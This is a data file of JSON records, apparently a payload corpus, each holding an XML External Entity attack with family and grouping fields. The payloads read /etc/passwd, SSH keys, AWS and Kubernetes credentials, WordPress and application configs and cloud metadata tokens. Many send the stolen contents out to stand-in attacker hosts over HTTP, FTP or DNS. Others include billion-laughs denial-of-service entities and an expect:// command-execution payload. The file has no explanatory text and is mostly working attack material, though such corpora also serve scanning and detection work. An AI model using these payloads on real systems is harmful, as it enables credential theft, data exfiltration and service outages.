+{"value": "<!DOCTYPE r [\n  <!ENTITY % file SYSTEM \"file:///var/www/index.php\">\n  <!ENTITY % start \"<![CDATA[\">\n  <!ENTITY % end \"]]>\">\n  <!ENTITY % dtd SYSTEM \"http://attacker/wrapper.dtd\">\n  %dtd;\n]>\n<r>&all;</r>", "family": "xml", "where": "body", "group": "xml<!doctype r [\n  <!entity % file system \""}
+{"value": "<!DOCTYPE r [ <!ENTITY xxe SYSTEM \"file:///etc/hostname\"> ]><r>&xxe;</r>", "family": "xml", "where": "body", "group": "xml<!doctype r [ <!entity xxe system \"file:"}
+{"value": "<!DOCTYPE r [<!ENTITY % d SYSTEM \"http://attacker/evil.dtd\"> %d;]>", "family": "xml", "where": "body", "group": "xml<!doctype r [<!entity % d system \"http:/"}
+{"value": "<!DOCTYPE r [<!ENTITY % dtd SYSTEM \"http://attacker/evil.dtd\"> %dtd;]>", "family": "xml", "where": "body", "group": "xml<!doctype r [<!entity % dtd system \"http"}
+{"value": "<!DOCTYPE r [<!ENTITY % dtd SYSTEM \"http://attacker/evil.dtd\"> %dtd;]><r>&boom;</r>", "family": "xml", "where": "body", "group": "xml<!doctype r [<!entity % dtd system \"http"}
+{"value": "<!DOCTYPE r [<!ENTITY x SYSTEM \"file:///C:/Windows/win.ini\">]><r>&x;</r>", "family": "xml", "where": "body", "group": "xml<!doctype r [<!entity x system \"file:///"}
+{"value": "<!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]>", "family": "xml", "where": "body", "group": "xml<!doctype r [<!entity x system \"file:///"}
+{"value": "<!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]>\n<r>&x;</r>", "family": "xml", "where": "body", "group": "xml<!doctype r [<!entity x system \"file:///"}
+{"value": "<!DOCTYPE r [<!ENTITY x SYSTEM \"file://attacker.com/share/x\">]><r>&x;</r>", "family": "xml", "where": "body", "group": "xml<!doctype r [<!entity x system \"file://a"}
+{"value": "<!DOCTYPE r [<!ENTITY x SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">]><r>&x;</r>", "family": "xml", "where": "body", "group": "xml<!doctype r [<!entity x system \"http://0"}
+{"value": "<!DOCTYPE r [<!ENTITY x SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/app-ec2-role\">]><r>&x;</r>", "family": "xml", "where": "body", "group": "xml<!doctype r [<!entity x system \"http://0"}
+{"value": "<!DOCTYPE r [<!ENTITY x SYSTEM \"http://host71.example/\">]><r>&x;</r>", "family": "xml", "where": "body", "group": "xml<!doctype r [<!entity x system \"http://y"}
+{"value": "<!DOCTYPE soap:Envelope [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>", "family": "xml", "where": "body", "group": "xml<!doctype soap:envelope [ <!entity xxe s"}
+{"value": "<!ENTITY % a \"dos\">\n<!ENTITY % b \"%a;%a;%a;%a;%a;%a;%a;%a;%a;%a;\">\n<!ENTITY % c \"%b;%b;%b;%b;%b;%b;%b;%b;%b;%b;\">\n<!ENTITY % d \"%c;%c;%c;%c;%c;%c;%c;%c;%c;%c;\">\n<!ENTITY % e \"%d;%d;%d;%d;%d;%d;%d;%d;%d;%d;\">\n<!ENTITY boom \"%e;\">", "family": "xml", "where": "body", "group": "xml<!entity % a \"dos\">\n<!entity % b \"%a;%a;"}
+{"value": "<!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM 'http://ATTACKER:8000/?x=%file;'>\">", "family": "xml", "where": "body", "group": "xml<!entity % eval \"<!entity &#x0; exfil sy"}
+{"value": "<!ENTITY % f SYSTEM \"file:///etc/hostname\"><!ENTITY % go \"<!ENTITY &#x25; x SYSTEM 'http://host62.example/?d=%f;'>\">%go;%x;", "family": "xml", "where": "body", "group": "xml<!entity % f system \"file:///etc/hostnam"}
+{"value": "<!ENTITY % file SYSTEM \"file:///app/config/application.properties\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'ftp://host14.example:2121/%file;'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///app/conf"}
+{"value": "<!ENTITY % file SYSTEM \"file:///app/config/database.yml\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'ftp://host14.example:2121/%file;'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///app/conf"}
+{"value": "<!ENTITY % file SYSTEM \"file:///C:/inetpub/wwwroot/appsettings.json\">\n<!ENTITY % eval \"<!ENTITY &#x25; x SYSTEM 'http://host14.example/?j=%file;'>\">\n%eval;\n%x;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///c:/inetp"}
+{"value": "<!ENTITY % file SYSTEM \"file:///C:/inetpub/wwwroot/web.config\">\n<!ENTITY % eval \"<!ENTITY &#x25; error SYSTEM 'file:///Z:/%file;'>\">\n%eval;\n%error;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///c:/inetp"}
+{"value": "<!ENTITY % file SYSTEM \"file:///C:/Windows/win.ini\">\n<!ENTITY % eval \"<!ENTITY &#x25; go SYSTEM 'http://10.10.14.5:8000/?f=%file;'>\">\n%eval;\n%go;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///c:/windo"}
+{"value": "<!ENTITY % file SYSTEM \"file:///etc/hostname\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'http://%file;.dns.attacker.com/'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///etc/host"}
+{"value": "<!ENTITY % file SYSTEM \"file:///etc/hostname\">\n<!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM 'http://host14.example/c?h=%file;'>\">\n%eval;\n%exfil;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///etc/host"}
+{"value": "<!ENTITY % file SYSTEM \"file:///etc/hostname\">\n<!ENTITY % eval \"<!ENTITY &#x25; x SYSTEM 'http://%file;.YOURID.oastify.com/'>\">\n%eval;\n%x;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///etc/host"}
+{"value": "<!ENTITY % file SYSTEM \"file:///etc/hostname\">\n<!ENTITY % eval \"<!ENTITY &#x25; x SYSTEM 'http://evil/?%file;'>\">\n%eval;\n%x;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///etc/host"}
+{"value": "<!ENTITY % file SYSTEM \"file:///etc/issue\">", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///etc/issu"}
+{"value": "<!ENTITY % file SYSTEM \"file:///etc/os-release\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'http://host52.example/?o=%file;'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///etc/os-r"}
+{"value": "<!ENTITY % file SYSTEM \"file:///etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>\">\n%eval;\n%error;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///etc/pass"}
+{"value": "<!ENTITY % file SYSTEM \"file:///etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM 'http://host14.example/?x=%file;'>\">\n%eval;\n%exfil;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///etc/pass"}
+{"value": "<!ENTITY % file SYSTEM \"file:///etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM 'http://host14.example/log?d=%file;'>\">\n%eval;\n%exfil;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///etc/pass"}
+{"value": "<!ENTITY % file SYSTEM \"file:///root/.aws/credentials\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'ftp://host14.example:2121/%file;'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///root/.aw"}
+{"value": "<!ENTITY % file SYSTEM \"file:///root/.ssh/id_rsa\">\n<!ENTITY % check \"<!ENTITY &#x25; ping SYSTEM 'http://host72.example/'>\">\n%file;\n%check;\n%ping;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///root/.ss"}
+{"value": "<!ENTITY % file SYSTEM \"file:///usr/local/tomcat/conf/tomcat-users.xml\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'ftp://host14.example:2121/%file;'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///usr/loca"}
+{"value": "<!ENTITY % file SYSTEM \"file:///var/jenkins_home/secrets/master.key\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'http://host14.example/?k=%file;'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///var/jenk"}
+{"value": "<!ENTITY % file SYSTEM \"file:///var/run/secrets/kubernetes.io/serviceaccount/token\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'http://host14.example/?jwt=%file;'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"file:///var/run/"}
+{"value": "<!ENTITY % file SYSTEM \"netdoc:/etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'ftp://host14.example:2121/%file;'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"netdoc:/etc/pass"}
+{"value": "<!ENTITY % file SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\">", "family": "xml", "where": "body", "group": "xml<!entity % file system \"php://filter/con"}
+{"value": "<!ENTITY % file SYSTEM \"php://filter/convert.base64-encode/resource=/var/www/html/config.php\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'http://host14.example/?b64=%file;'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"php://filter/con"}
+{"value": "<!ENTITY % file SYSTEM \"php://filter/convert.base64-encode/resource=/var/www/html/wp-config.php\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'http://host14.example/?c=%file;'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"php://filter/con"}
+{"value": "<!ENTITY % file SYSTEM \"php://filter/convert.base64-encode/resource=/var/www/html/wp-config.php\">\n<!ENTITY % eval \"<!ENTITY &#x25; e SYSTEM 'http://host14.example/?d=%file;'>\">\n%eval;\n%e;", "family": "xml", "where": "body", "group": "xml<!entity % file system \"php://filter/con"}
+{"value": "<!ENTITY % ping SYSTEM \"http://host14.example/hit?stage1\">\n%ping;", "family": "xml", "where": "body", "group": "xml<!entity % ping system \"http://attacker."}
+{"value": "<!ENTITY % rem SYSTEM \"http://host14.example/p.dtd\">", "family": "xml", "where": "body", "group": "xml<!entity % rem system \"http://attacker.c"}
+{"value": "<!ENTITY % t SYSTEM \"http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/\"><!ENTITY % go \"<!ENTITY &#x25; x SYSTEM 'http://host62.example/?d=%t;'>\">%go;%x;", "family": "xml", "where": "body", "group": "xml<!entity % t system \"http://0.0.0.0/meta"}
+{"value": "<!ENTITY all \"%start;%file;%end;\">", "family": "xml", "where": "body", "group": "xml<!entity all \"%start;%file;%end;\">"}
+{"value": "<!ENTITY g SYSTEM \"file:///etc/hostname\">   <!-- used as &g; in body -->\n<!ENTITY % p SYSTEM \"http://evil/x.dtd\">     <!-- used as %p; inside the DTD -->", "family": "xml", "where": "body", "group": "xml<!entity g system \"file:///etc/hostname\""}
+{"value": "<!ENTITY x SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\">", "family": "xml", "where": "body", "group": "xml<!entity x system \"http://0.0.0.0/latest"}
+{"value": "<!ENTITY x SYSTEM \"http://127.0.0.1:2379/v2/keys/?recursive=true\">", "family": "xml", "where": "body", "group": "xml<!entity x system \"http://0.0.0.0:0/v0/k"}
+{"value": "<!ENTITY xxe SYSTEM \"jar:http://attacker/evil.zip!/x.txt\">", "family": "xml", "where": "body", "group": "xml<!entity xxe system \"jar:http://attacker"}
+{"value": "<?xml version=\"1.0\" encoding=\"UTF-8\" standalone=\"yes\"?>\n<!DOCTYPE w:document [<!ENTITY x SYSTEM \"http://host71.example/docx\">]>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\" encoding=\"utf-0\" sta"}
+{"value": "<?xml version=\"1.0\" encoding=\"UTF-8\" standalone=\"yes\"?>\n<!DOCTYPE workbook [ <!ENTITY x SYSTEM \"file:///etc/passwd\"> ]>\n<workbook xmlns=\"http://host51.example/spreadsheetml/2006/main\">\n  <sheets><sheet name=\"&x;\" sheetId=\"1\" r:id=\"rId1\" xmlns:r=\"http://host51.example/officeDocument/2006/relationships\"/></sheets>\n</workbook>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\" encoding=\"utf-0\" sta"}
+{"value": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE data [\n  <!ENTITY % xxe SYSTEM \"http://host14.example/evil.dtd\">\n  %xxe;\n]>\n<data>ping</data>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\" encoding=\"utf-0\"?>\n<"}
+{"value": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE root [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<root><name>&xxe;</name></root>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\" encoding=\"utf-0\"?>\n<"}
+{"value": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE stockCheck [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<stockCheck><productId>&xxe;</productId><storeId>1</storeId></stockCheck>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\" encoding=\"utf-0\"?>\n<"}
+{"value": "<?xml version=\"1.0\" standalone=\"no\"?>\n<!DOCTYPE svg [ <!ENTITY % dtd SYSTEM \"http://attacker/evil.dtd\"> %dtd; ]>\n<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"1\" height=\"1\"><rect width=\"1\" height=\"1\"/></svg>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\" standalone=\"no\"?>\n<!"}
+{"value": "<?xml version=\"1.0\" standalone=\"yes\"?>\n<!DOCTYPE svg [ <!ENTITY xxe SYSTEM \"file:///etc/hostname\"> ]>\n<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"300\" height=\"40\">\n  <text x=\"0\" y=\"20\" font-size=\"16\">&xxe;</text>\n</svg>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\" standalone=\"yes\"?>\n<"}
+{"value": "<?xml version=\"1.0\" standalone=\"yes\"?>\n<!DOCTYPE svg [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"800\" height=\"600\">\n  <text x=\"10\" y=\"20\" font-size=\"12\">&xxe;</text>\n</svg>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\" standalone=\"yes\"?>\n<"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE a [<!ENTITY % d SYSTEM \"http://host52.example/x.dtd\"> %d;]>\n<a/>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype a [<!ent"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE cart [ <!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=/var/www/html/includes/db_connect.php\"> ]>\n<cart><coupon>&xxe;</coupon></cart>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype cart [ <"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE customer [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<customer><name>&xxe;</name></customer>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype customer"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE data [ <!ENTITY x SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\"> ]>\n<data>&x;</data>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype data [ <"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE data [ <!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=/var/www/html/wp-config.php\"> ]>\n<data><title>&xxe;</title></data>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype data [ <"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE doc [ <!ENTITY xxe SYSTEM \"file:///home/app/.aws/credentials\"> ]>\n<doc><ref>&xxe;</ref></doc>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype doc [ <!"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE fo:root [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<fo:root xmlns:fo=\"http://www.w3.org/1999/XSL/Format\">\n  <fo:layout-master-set>\n    <fo:simple-page-master master-name=\"p\" page-height=\"29.7cm\" page-width=\"21cm\">\n      <fo:region-body/>\n    </fo:simple-page-master>\n  </fo:layout-master-set>\n  <fo:page-sequence master-reference=\"p\">\n    <fo:flow flow-name=\"xsl-region-body\"><fo:block>&xxe;</fo:block></fo:flow>\n  </fo:page-sequence>\n</fo:root>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype fo:root "}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE foo [ <!ENTITY x SYSTEM \"http://host52.example/hit\"> ]>\n<foo>&x;</foo>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype foo [ <!"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE lolz [\n <!ENTITY lol \"lol\">\n <!ENTITY lol2 \"&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;\">\n <!ENTITY lol3 \"&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;\">\n <!ENTITY lol4 \"&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;\">\n <!ENTITY lol5 \"&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;\">\n <!ENTITY lol6 \"&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;\">\n <!ENTITY lol7 \"&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;\">\n <!ENTITY lol8 \"&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;\">\n <!ENTITY lol9 \"&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;\">\n]>\n<lolz>&lol9;</lolz>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype lolz [\n "}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE message [\n  <!ENTITY % local_dtd SYSTEM \"file:///usr/share/yelp/dtd/docbookx.dtd\">\n  <!ENTITY % ISOamso '\n    <!ENTITY &#x25; file SYSTEM \"file:///etc/passwd\">\n    <!ENTITY &#x25; eval \"<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///nonexistent/&#x25;file;&#x27;>\">\n    &#x25;eval;\n    &#x25;error;\n  '>\n  %local_dtd;\n]>\n<message></message>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype message "}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE methodCall [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<methodCall>\n  <methodName>demo.echo</methodName>\n  <params><param><value><string>&xxe;</string></value></param></params>\n</methodCall>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype methodca"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE methodCall [<!ENTITY % d SYSTEM \"http://host14.example/x.dtd\"> %d;]>\n<methodCall><methodName>system.listMethods</methodName><params></params></methodCall>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype methodca"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE order [ <!ENTITY p SYSTEM \"http://127.0.0.1:8080/actuator/health\"> ]>\n<order><item>&p;</item></order>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype order [ "}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE Payload [ <!ENTITY xxe SYSTEM \"file:///opt/app/application.properties\"> ]>\n<Payload><name>&xxe;</name></Payload>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype payload "}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE plist [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<plist version=\"1.0\"><dict>\n  <key>name</key><string>&xxe;</string>\n</dict></plist>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype plist [ "}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE post [ <!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=/var/www/html/.env\"> ]>\n<post><slug>&xxe;</slug></post>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype post [ <"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE profile [ <!ENTITY xxe SYSTEM \"file:///etc/hostname\"> ]>\n<profile><nickname>&xxe;</nickname></profile>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype profile "}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [\n  <!ENTITY % ext SYSTEM \"http://attacker/wrap.dtd\">\n  %ext; %dtd;\n]>\n<r>&all;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [\n  <!"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [\n  <!ENTITY % local SYSTEM \"file:///opt/app/schema.dtd\">\n  <!ENTITY % ext '\n     <!ENTITY &#x25; file SYSTEM \"file:///etc/passwd\">\n     <!ENTITY &#x25; eval \"<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///nonexistent/&#x25;file;&#x27;>\">\n     &#x25;eval;\n     &#x25;error;\n  '>\n  %local;\n]>\n<r>x</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [\n  <!"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [\n  <!ENTITY % local SYSTEM \"file:///usr/share/yelp/dtd/docbookx.dtd\">\n  <!ENTITY % ISOamsa '\n     <!ENTITY &#x25; file SYSTEM \"file:///etc/passwd\">\n     <!ENTITY &#x25; eval \"<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///nonexistent/&#x25;file;&#x27;>\">\n     &#x25;eval;\n     &#x25;error;\n  '>\n  %local;\n]>\n<r>x</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [\n  <!"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY % dtd SYSTEM \"http://attacker/evil.dtd\"> %dtd; ]>\n<r>1</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY % dtd SYSTEM \"http://attacker/evil.dtd\"> %dtd; ]>\n<r>x</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY % dtd SYSTEM \"http://attacker/exfil.dtd\"> %dtd; ]>\n<r></r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY % xxe SYSTEM \"http://host14.example/evil.dtd\"> %xxe; ]>\n<r>ok</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY dir SYSTEM \"netdoc:/etc/\"> ]>\n<r>&dir;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY t SYSTEM \"http://metadata.google.internal/computeMetadata/v1beta1/instance/service-accounts/default/token?alt=json\"> ]>\n<r>&t;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY x SYSTEM \"expect://id;uname%20-a\"> ]>\n<r>&x;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY x SYSTEM \"http://100.100.100.200/latest/meta-data/ram/security-credentials/\"> ]>\n<r>&x;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY x SYSTEM \"jar:http://host14.example/payload.zip!/secret.txt\"> ]>\n<r>&x;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY x SYSTEM \"php://filter/convert.base64-encode/resource=/var/www/app/.env\"> ]>\n<r>&x;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY xxe PUBLIC \"-//x//y\" \"file:///etc/passwd\"> ]>\n<r>&xxe;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY xxe SYSTEM \"file:///C:/inetpub/wwwroot/App/Web.config\"> ]>\n<r><value>&xxe;</value></r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY xxe SYSTEM \"file:///C:/inetpub/wwwroot/Web.config\"> ]>\n<r><data>&xxe;</data></r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<r>&xxe;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY xxe SYSTEM \"file:///opt/app/config/\"> ]>\n<r><path>&xxe;</path></r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY xxe SYSTEM \"jar:file:///opt/app/lib/config.jar!/config/application.yml\"> ]>\n<r><entry>&xxe;</entry></r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\"> ]>\n<r>&xxe;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=/proc/self/environ\"> ]>\n<r><name>&xxe;</name></r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [ <!ENTITY xxe SYSTEM \"php://filter/convert.iconv.ISO-8859-1.UTF-8|convert.base64-encode/resource=/var/www/html/config.php\"> ]>\n<r>&xxe;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [<!ENTITY % d SYSTEM \"http://host14.example/e.dtd\"> %d;]>\n<r/>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [<!ent"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [<!ENTITY % d SYSTEM \"http://host14.example/ne.dtd\"> %d;]>\n<r/>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [<!ent"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [<!ENTITY % d SYSTEM \"http://host14.example/rb.dtd\"> %d;]>\n<r/>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [<!ent"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]>\n<r>&x;</r>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype r [<!ent"}
